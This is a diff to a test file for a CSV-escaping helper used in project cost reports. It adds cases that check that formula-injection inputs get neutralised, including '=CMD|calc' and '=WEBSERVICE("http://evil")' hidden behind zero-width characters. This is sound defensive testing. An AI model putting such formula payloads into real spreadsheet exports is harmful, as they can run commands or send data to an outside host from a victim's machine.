@@ -366,8 +366,22 @@ describe('costing-project-pnl pure helpers (#13188)', () => {
     expect(escapeCostingCsvCell('-50')).toBe('-50');
     expect(escapeCostingCsvCell('-125.50')).toBe('-125.50');
     expect(escapeCostingCsvCell('@SUM(A1)')).toBe("'@SUM(A1)");
-    expect(escapeCostingCsvCell('\tfoo')).toBe("'\tfoo");
+    expect(escapeCostingCsvCell('\tfoo')).toBe('"\'\tfoo"');
     expect(escapeCostingCsvCell('\rbar')).toBe('"\'\rbar"');
+    // #13205: invisible zero-width and leading-whitespace masks before formula prefixes, plus ; and \t quoting.
+    expect(escapeCostingCsvCell('\u200B=CMD|calc')).toBe("'\u200B=CMD|calc");
+    expect(escapeCostingCsvCell('\u200B=WEBSERVICE("http://evil")')).toBe(
+      '"\'\u200B=WEBSERVICE(""http://evil"")"',
+    );
+    expect(escapeCostingCsvCell('\uFEFF+100')).toBe("'\uFEFF+100");
+    expect(escapeCostingCsvCell(' =SUM(A1)')).toBe("' =SUM(A1)");
+    expect(escapeCostingCsvCell('  \u200B\t=1+1')).toBe('"\'  \u200B\t=1+1"');
+    expect(escapeCostingCsvCell('\n=SUM(A1)')).toBe('"\'\n=SUM(A1)"');
+    expect(escapeCostingCsvCell('\u200B-50')).toBe("'\u200B-50");
+    expect(escapeCostingCsvCell('alpha;beta')).toBe('"alpha;beta"');
+    expect(escapeCostingCsvCell('alpha\tbeta')).toBe('"alpha\tbeta"');
+    expect(escapeCostingCsvCell('alpha;=1+1')).toBe('"alpha;=1+1"');
+    expect(escapeCostingCsvCell('alpha\t=1+1')).toBe('"alpha\t=1+1"');
 
     const report = makeProjectPnl({
       projects: [
